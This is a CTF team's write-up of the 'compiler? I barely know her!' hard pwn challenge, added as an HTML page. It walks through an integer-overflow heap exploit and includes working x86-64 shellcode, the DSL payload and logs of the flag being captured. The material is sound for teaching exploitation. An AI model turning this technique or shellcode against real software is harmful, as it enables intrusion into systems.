@@ -1,0 +1,336 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>compiler? I barely know her! [Hard Version] · h4ckc0n 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="A runtime alloc overflows nelems*8 to a 1-byte buffer with a huge length, giving OOB writes into an RWX dispatch chunk the exit path jumps into - shellcode reads the flag." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/h4ckc0n-2026.html">h4ckc0n-2026</a> <span aria-hidden="true">/</span> <span>compiler-i-barely-know-her-hard</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>compiler? I barely know her! [Hard Version] <span class="page-sub">runtime overflow to shellcode</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-pwn">pwn</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">d4rk{sh3llc0de_1n_th3_b1g_26_132314}c0de</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<blockquote>
+<p><code>d4rk{sh3llc0de_1n_th3_b1g_26_132314}c0de</code></p>
+</blockquote>
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p>The service is an &quot;optimizing compiler&quot;: you submit a tiny DSL program (<code>dslc</code> → LLVM IR),
+the server links it against <code>runtime.o</code> with an LLVM-22 pass plugin
+(<code>compilerIBarelyKnowHerHard.so</code>) and runs the result inside a seccomp sandbox. Three facts,
+all recovered by reading the handout, chain into code execution:</p>
+<ol>
+<li><strong>Runtime integer overflow in <code>rt_alloc</code> (the actual bug).</strong> <code>runtime.o::rt_alloc(nelems)</code>
+computes <code>size = nelems * 8</code> (mod 2⁶⁴) but stores the <em>raw</em> <code>nelems</code> as the descriptor
+length. Choosing <code>nelems = 0x2000000000000000</code> (2⁶¹) makes <code>nelems*8 = 2⁶⁴ ≡ 0</code>, so the
+data allocation is <code>malloc(1)</code> while <code>desc-&gt;len</code> becomes 2⁶¹. Every <code>b[i]</code> access is
+bounds-checked against <code>desc-&gt;len</code>, so <code>b[i]</code> for huge <code>i</code> is &quot;in bounds&quot; → arbitrary
+read/write relative to the tiny heap chunk.</li>
+<li><strong>Buffer data pages are RWX.</strong> <code>rt_alloc</code> calls <code>make_rwx(data, size)</code> (<button type="button" class="wu-gloss" data-def="A syscall that changes the read/write/execute permissions of a memory page, e.g. making code writable for self-modification.">mprotect</button> RWX) on the
+data pointer of every buffer.</li>
+<li><strong><code>register(f)</code> gives a code-execution hook, and <code>rt_finish</code> calls the dispatch chunk
+itself.</strong> Hard <code>rt_register</code> mallocs a 0x100-byte chunk (<code>g_dispatch</code>), zeroes it, sets
+byte 0 to <code>0xc3</code> (<code>ret</code>) and <code>make_rwx</code>s it. At exit <code>rt_finish</code> does
+<code>call QWORD PTR [&amp;g_dispatch]</code> — i.e. it jumps to the <strong>address of the <code>g_dispatch</code> chunk</strong>
+(a <code>ret</code> stub in the hard build). Overwrite the chunk&#39;s bytes with shellcode and the exit
+path executes it.</li>
+</ol>
+<p>The sandbox does not block the I/O we need: the 35-instruction seccomp filter (extracted from
+<code>runtime.o</code> <code>.rodata</code>) only allows read/write/open/openat/close/lseek/fstat/newfstatat/mmap/
+munmap/mprotect/brk/rt_sigreturn/exit/exit_group and <code>KILL_PROCESS</code>es everything else. <code>open</code></p>
+<ul>
+<li><code>read</code> + <code>write</code> are permitted, so shellcode can read <code>flag.txt</code> (the handler <code>cp</code>s it into
+the program&#39;s cwd) with plain syscalls.</li>
+</ul>
+<h2 id="solution-exploit"><a class="wu-anchor" href="#solution-exploit" aria-hidden="true">#</a>Solution / Exploit</h2>
+<h3 id="1-the-overflow-in-rt-alloc"><a class="wu-anchor" href="#1-the-overflow-in-rt-alloc" aria-hidden="true">#</a>1. The overflow in <code>rt_alloc</code></h3>
+<p><code>rt_alloc(nelems)</code>:</p>
+<figure class="wu-code wu-code-output" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-text">size = nelems * 8          # wraps mod 2^64
+data = malloc(size)        # or arena bump
+desc-&gt;len = nelems         # RAW, un-truncated</code></pre>
+      
+    </figure><p>With <code>nelems = 0x2000000000000000 = 2^61</code>:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-text">2^61 * 8 = 2^64 ≡ 0        -&gt; malloc(1)
+desc-&gt;len = 2^61           -&gt; every b[i] for i &lt; 2^61 is &quot;in bounds&quot;</code></pre>
+      
+    </figure><p><code>dslc</code> emits the bounds check as <code>select ok, data+8*i, inttoptr(1)</code> — i.e. once <code>len</code> is huge
+the access is genuinely unchecked. So a buffer of length 2⁶¹ is a free arbitrary read/write
+window starting at a 1-byte heap chunk.</p>
+<h3 id="2-rwx-buffer-pages"><a class="wu-anchor" href="#2-rwx-buffer-pages" aria-hidden="true">#</a>2. RWX buffer pages</h3>
+<p><code>rt_alloc</code> calls <code>make_rwx(data, size)</code> on the data pointer of every buffer, so the pages
+behind <code>data</code> are executable as well as writable. That is what makes &quot;write shellcode into the
+overflow window, then jump to it&quot; viable.</p>
+<h3 id="3-the-register-rt-finish-hook"><a class="wu-anchor" href="#3-the-register-rt-finish-hook" aria-hidden="true">#</a>3. The <code>register</code> / <code>rt_finish</code> hook</h3>
+<p>Hard <code>rt_register</code>:</p>
+<ul>
+<li>mallocs a 0x100-byte chunk <code>g_dispatch</code>,</li>
+<li>zeroes it,</li>
+<li>sets <strong>byte 0 to <code>0xc3</code> (<code>ret</code>)</strong>,</li>
+<li><code>make_rwx</code>s it.</li>
+</ul>
+<p>At exit <code>rt_finish</code> does <code>call QWORD PTR [&amp;g_dispatch]</code> — it jumps to the <strong>address of the
+<code>g_dispatch</code> chunk</strong>, not to <code>*(void**)chunk</code>. This was the key subtlety: an earlier harness
+(<code>comphard-harness3</code>) that overwrote the chunk with a <em>pointer</em> segfaulted, which disproved the
+<code>*(g_dispatch)</code> reading and proved the chunk-address reading.</p>
+<h3 id="4-heap-layout"><a class="wu-anchor" href="#4-heap-layout" aria-hidden="true">#</a>4. Heap layout</h3>
+<p>Deterministic; no frees ⇒ contiguous top-chunk allocations:</p>
+<figure class="wu-code wu-code-output" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-text">D = data_b   (alloc(2^61) -&gt; 0x20-byte data chunk, len = 2^61)
+D+0x20 = desc_c   (alloc(8))
+D+0x40 = data_c
+D+0x90 = g_dispatch  payload   -&gt;  b[18]   (validated locally with the target libc)</code></pre>
+      
+    </figure><p>So <code>b[18..25]</code> are exactly the 64 bytes of the <code>g_dispatch</code> chunk. Writing the shellcode there
+is all that is needed; <code>rt_finish</code> then jumps into it. The <code>let c = alloc(8);</code> keeps
+<code>g_dispatch</code> at index 18.</p>
+<h3 id="5-shellcode"><a class="wu-anchor" href="#5-shellcode" aria-hidden="true">#</a>5. Shellcode</h3>
+<p>64 bytes: <code>open(&quot;flag.txt&quot;,0); read(fd,rsp,0x100); write(1,rsp,n); exit(0)</code>
+(<code>comphard-mkshell.py</code>):</p>
+<figure class="wu-code" data-lines="23">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">sc = <span class="hljs-built_in">bytes</span>([</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    <span class="hljs-number">0x48</span>,<span class="hljs-number">0x31</span>,<span class="hljs-number">0xc0</span>,                    <span class="hljs-comment"># xor rax,rax</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">    <span class="hljs-number">0x50</span>,                              <span class="hljs-comment"># push rax           (nul terminator)</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">    <span class="hljs-number">0x48</span>,<span class="hljs-number">0xbb</span>,<span class="hljs-number">0x66</span>,<span class="hljs-number">0x6c</span>,<span class="hljs-number">0x61</span>,<span class="hljs-number">0x67</span>,<span class="hljs-number">0x2e</span>,<span class="hljs-number">0x74</span>,<span class="hljs-number">0x78</span>,<span class="hljs-number">0x74</span>,  <span class="hljs-comment"># movabs rbx,&quot;flag.txt&quot;</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">    <span class="hljs-number">0x53</span>,                              <span class="hljs-comment"># push rbx</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">    <span class="hljs-number">0x48</span>,<span class="hljs-number">0x89</span>,<span class="hljs-number">0xe7</span>,                    <span class="hljs-comment"># mov rdi,rsp        (path)</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">    <span class="hljs-number">0x48</span>,<span class="hljs-number">0x31</span>,<span class="hljs-number">0xf6</span>,                    <span class="hljs-comment"># xor rsi,rsi</span></span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">    <span class="hljs-number">0x48</span>,<span class="hljs-number">0x31</span>,<span class="hljs-number">0xd2</span>,                    <span class="hljs-comment"># xor rdx,rdx</span></span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc">    <span class="hljs-number">0xb0</span>,<span class="hljs-number">0x02</span>,                         <span class="hljs-comment"># mov al,2           SYS_open</span></span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc">    <span class="hljs-number">0x0f</span>,<span class="hljs-number">0x05</span>,                         <span class="hljs-comment"># syscall</span></span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc">    <span class="hljs-number">0x89</span>,<span class="hljs-number">0xc7</span>,                         <span class="hljs-comment"># mov edi,eax        fd</span></span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc">    <span class="hljs-number">0x48</span>,<span class="hljs-number">0x89</span>,<span class="hljs-number">0xe6</span>,                    <span class="hljs-comment"># mov rsi,rsp        buf</span></span></span>
+<span class="wu-line" data-line="13"><span class="wu-ln">13</span><span class="wu-lc">    <span class="hljs-number">0xba</span>,<span class="hljs-number">0x00</span>,<span class="hljs-number">0x01</span>,<span class="hljs-number">0x00</span>,<span class="hljs-number">0x00</span>,          <span class="hljs-comment"># mov edx,0x100</span></span></span>
+<span class="wu-line" data-line="14"><span class="wu-ln">14</span><span class="wu-lc">    <span class="hljs-number">0x48</span>,<span class="hljs-number">0x31</span>,<span class="hljs-number">0xc0</span>,                    <span class="hljs-comment"># xor rax,rax        SYS_read</span></span></span>
+<span class="wu-line" data-line="15"><span class="wu-ln">15</span><span class="wu-lc">    <span class="hljs-number">0x0f</span>,<span class="hljs-number">0x05</span>,                         <span class="hljs-comment"># syscall</span></span></span>
+<span class="wu-line" data-line="16"><span class="wu-ln">16</span><span class="wu-lc">    <span class="hljs-number">0x89</span>,<span class="hljs-number">0xc2</span>,                         <span class="hljs-comment"># mov edx,eax        n</span></span></span>
+<span class="wu-line" data-line="17"><span class="wu-ln">17</span><span class="wu-lc">    <span class="hljs-number">0xbf</span>,<span class="hljs-number">0x01</span>,<span class="hljs-number">0x00</span>,<span class="hljs-number">0x00</span>,<span class="hljs-number">0x00</span>,          <span class="hljs-comment"># mov edi,1</span></span></span>
+<span class="wu-line" data-line="18"><span class="wu-ln">18</span><span class="wu-lc">    <span class="hljs-number">0xb0</span>,<span class="hljs-number">0x01</span>,                         <span class="hljs-comment"># mov al,1           SYS_write</span></span></span>
+<span class="wu-line" data-line="19"><span class="wu-ln">19</span><span class="wu-lc">    <span class="hljs-number">0x0f</span>,<span class="hljs-number">0x05</span>,                         <span class="hljs-comment"># syscall</span></span></span>
+<span class="wu-line" data-line="20"><span class="wu-ln">20</span><span class="wu-lc">    <span class="hljs-number">0xb0</span>,<span class="hljs-number">0x3c</span>,                         <span class="hljs-comment"># mov al,60          SYS_exit</span></span></span>
+<span class="wu-line" data-line="21"><span class="wu-ln">21</span><span class="wu-lc">    <span class="hljs-number">0x31</span>,<span class="hljs-number">0xff</span>,                         <span class="hljs-comment"># xor edi,edi</span></span></span>
+<span class="wu-line" data-line="22"><span class="wu-ln">22</span><span class="wu-lc">    <span class="hljs-number">0x0f</span>,<span class="hljs-number">0x05</span>,                         <span class="hljs-comment"># syscall</span></span></span>
+<span class="wu-line" data-line="23"><span class="wu-ln">23</span><span class="wu-lc">])</span></span></code></pre>
+      
+    </figure><p>The 64 bytes are packed as eight <button type="button" class="wu-gloss" data-def="A byte order where the least-significant byte is stored first.">little-endian</button> i64s and emitted as <code>b[18..25] = &lt;value&gt;</code>
+statements.</p>
+<h3 id="6-payload-comphard-payloaddsl"><a class="wu-anchor" href="#6-payload-comphard-payloaddsl" aria-hidden="true">#</a>6. Payload (<code>comphard-payload.dsl</code>)</h3>
+<figure class="wu-code wu-code-output" data-lines="12">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-text">fn f() { return 0; }
+let b = alloc(0x2000000000000000);   // len = 2^61, but only 1 byte allocated -&gt; OOB window
+let c = alloc(8);                    // keeps g_dispatch at index 18
+register(f);                         // malloc + make_rwx the g_dispatch (0x100) chunk
+b[18] = 7811136522987516232;
+b[19] = 5211637254491891553;
+b[20] = -3300776829659846775;
+b[21] = -8554368100880940368;
+b[22] = 3551088306198461158;
+b[23] = 492317220081600;
+b[24] = 4373000800187711488;
+b[25] = -8029759187366969551;        // shellcode INTO g_dispatch</code></pre>
+      
+    </figure><p><code>comphard-solve.py</code> builds these qwords from the shellcode bytes and (with <code>send</code>) drives the
+socket; the generated <code>comphard-payload.ll</code> shows the <code>select ok, data+8*i, inttoptr(1)</code> stores
+at indices 18..25.</p>
+<h3 id="7-live-proof-twice-gentle-one-submit-per-connection"><a class="wu-anchor" href="#7-live-proof-twice-gentle-one-submit-per-connection" aria-hidden="true">#</a>7. Live proof (twice, gentle — one submit per connection)</h3>
+<figure class="wu-code wu-code-output" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-text">$ python3 comphard-send2.py
+banner   b'== h4ckc0n :: compiler I barely know her ==\n  1) easy\n  2) hard\nchoice&gt; '
+after2   b'== optimizing compiler :: HARD ==\nSend your .dsl program, then a line with __EOF__ ...'
+RAW OUTPUT: b'== compiling ==\n== running ==\nd4rk{sh3llc0de_1n_th3_b1g_26_132314}c0de\n== done ==\n'</code></pre>
+      
+    </figure><p>Full transcript (<code>comphard-remote-transcript.txt</code>):</p>
+<figure class="wu-code wu-code-output" data-lines="11">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-text">[remote] == h4ckc0n :: compiler I barely know her ==
+  1) easy
+  2) hard
+choice&gt;
+[remote after '2'] == optimizing compiler :: HARD ==
+Send your .dsl program, then a line with __EOF__ (max 65536 bytes):
+
+[remote output] == compiling ==
+== running ==
+d4rk{sh3llc0de_1n_th3_b1g_26_132314}c0de
+== done ==</code></pre>
+      
+    </figure><h3 id="8-offline-proof-of-every-primitive"><a class="wu-anchor" href="#8-offline-proof-of-every-primitive" aria-hidden="true">#</a>8. Offline proof of every primitive</h3>
+<p>Using the target <code>libc.so.6</code> + <code>ld-linux</code> from the handout:</p>
+<figure class="wu-code wu-code-output" data-lines="9">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-8" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-8"><code class="language-text">$ gcc -O0 -o comphard-harness2 comphard-harness2.c handout/runtime.o
+$ ./handout/ld-linux-x86-64.so.2 --library-path handout ./comphard-harness2
+D=0x5555706b72c0  data_c=0x5555706b7300
+b[ 4] = 0x00005555706b7300      # data_c
+b[18] = 0x00000000000000c3      # g_dispatch chunk first qword (the ret stub)
+
+$ gcc -O0 -o comphard-h9 comphard-h9.c handout/runtime.o   # shellcode written into g_dispatch
+$ ./handout/ld-linux-x86-64.so.2 --library-path handout ./comphard-h9
+d4rk{LOCAL_TEST_FLAG_comphard}</code></pre>
+      
+    </figure><p><code>comphard-harness3</code>, which instead overwrote the chunk with a <em>pointer</em>, segfaulted — this
+disproved the <code>*(g_dispatch)</code> reading and proved <code>rt_finish</code> jumps to the chunk address.</p>
+<h2 id="flags"><a class="wu-anchor" href="#flags" aria-hidden="true">#</a>Flag(s)</h2>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-9" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-9"><code class="language-text">d4rk{sh3llc0de_1n_th3_b1g_26_132314}c0de</code></pre>
+      
+    </figure><p>Exact bytes on the wire, reproduced twice: <code>d4rk{sh3llc0de_1n_th3_b1g_26_132314}c0de\n</code>. The
+runtime <code>flag.txt</code> really does carry the trailing <code>c0de</code> after the closing brace — confirmed
+from a <code>repr()</code> of the raw socket output, not a paste artifact.</p>
+<h2 id="notes-pitfalls"><a class="wu-anchor" href="#notes-pitfalls" aria-hidden="true">#</a>Notes / Pitfalls</h2>
+<ul>
+<li><strong><code>rt_finish</code> calls the chunk address, not the pointer in it.</strong> The obvious reading
+(<code>jmp *(void**)g_dispatch</code>) is wrong for the hard build; the harness that assumed it
+segfaulted. The fix is to write the shellcode <em>into</em> the chunk, not a pointer to it.</li>
+<li><strong>The LLVM-22 plugin is a decoy here.</strong> It is a forward store→load value propagator
+(<code>compilerIBarelyKnowHer...Forwarder::runOnBlock</code>) that omits call-clobber invalidation; it
+is not needed for this chain (the exploit lives in the runtime), so no plugin-specific trick
+was required.</li>
+<li><strong>Sandbox is permissive enough.</strong> The seccomp filter allows <code>open</code>/<code>read</code>/<code>write</code>, so no
+<button type="button" class="wu-gloss" data-def="Return-oriented programming: chaining existing code fragments (gadgets) via the stack to execute arbitrary logic without injecting new code.">ROP</button>/ret2libc gymnastics are needed — plain syscalls read the flag.</li>
+<li><strong>Layout is deterministic.</strong> No frees means contiguous top-chunk allocations; <code>b[18]</code> is
+always the <code>g_dispatch</code> chunk. The <code>alloc(8)</code> after the big <code>alloc</code> is what keeps the index
+at 18.</li>
+<li><strong>One submit per connection.</strong> The remote was exercised gently (twice total, one submit per
+connection) to avoid hammering the shared service.</li>
+</ul>
+
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#summary">Summary</a></li><li><a href="#solution-exploit">Solution / Exploit</a><ol class="wu-toc-sub"><li><a href="#1-the-overflow-in-rt-alloc">1. The overflow in rt_alloc</a></li><li><a href="#2-rwx-buffer-pages">2. RWX buffer pages</a></li><li><a href="#3-the-register-rt-finish-hook">3. The register / rt_finish hook</a></li><li><a href="#4-heap-layout">4. Heap layout</a></li><li><a href="#5-shellcode">5. Shellcode</a></li><li><a href="#6-payload-comphard-payloaddsl">6. Payload (comphard-payload.dsl)</a></li><li><a href="#7-live-proof-twice-gentle-one-submit-per-connection">7. Live proof (twice, gentle — one submit per connection)</a></li><li><a href="#8-offline-proof-of-every-primitive">8. Offline proof of every primitive</a></li></ol></li><li><a href="#flags">Flag(s)</a></li><li><a href="#notes-pitfalls">Notes / Pitfalls</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev" href="compiler-i-barely-know-her.html"><span class="wu-pager-dir">&larr; Previous</span><span class="wu-pager-name">compiler? I barely know her!</span></a>
+    <a class="wu-pager-link wu-pager-next" href="d4rkm0n-red.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">d4rkm0n r3d</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
